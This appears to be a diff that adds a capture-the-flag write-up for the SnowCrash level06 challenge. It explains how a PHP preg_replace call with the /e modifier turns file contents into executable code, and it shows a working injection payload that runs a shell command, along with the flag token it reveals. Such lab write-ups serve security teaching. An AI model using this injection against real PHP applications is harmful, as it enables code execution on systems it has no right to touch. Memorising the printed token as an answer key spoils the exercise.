@@ -1,0 +1,23 @@
+level06@SnowCrash:~$ ./level06
+PHP Warning:  file_get_contents(): Filename cannot be empty in /home/user/level06/level06.php on line 4  (expects a filename as an argument)
+
+let's provide an argument to the binary file :
+
+						level06@SnowCrash:~$ echo halo > /tmp/testo
+						level06@SnowCrash:~$ ./level06 /tmp/testo
+						halo
+so we understand that the argument passed to the binary file is passed to the level06.php and that .php reads the content of the file and print it in the STDOUT
+
+the file is readed by this line $a = file_get_contents($y); The file_get_contents() function is a built-in PHP function that reads the entire contents of a file (local or remote URL) into a string
+
+preg_replace() function performs a search and replace operation on a string using regular expressions
+in our code preg_replace("/(\[x (.*)\])/e", "y(\"\\2\")", $a); this line searches inside the file content
+The mistake is /e because it execute as PHP code, that's why user text becomes executable
+
+so we inject the command getflag in the PHP file:
+
+						level06@SnowCrash:~$  echo '[x ${`getflag`} ]' > /tmp/getflag06
+						level06@SnowCrash:~$ ./level06 /tmp/getflag06
+						PHP Notice:  Undefined variable: Check flag.Here is your token : wiok45aaoguiboiki2tuin6ub
+ 						in /home/user/level06/level06.php(4) : regexp code on line 1
+ 						
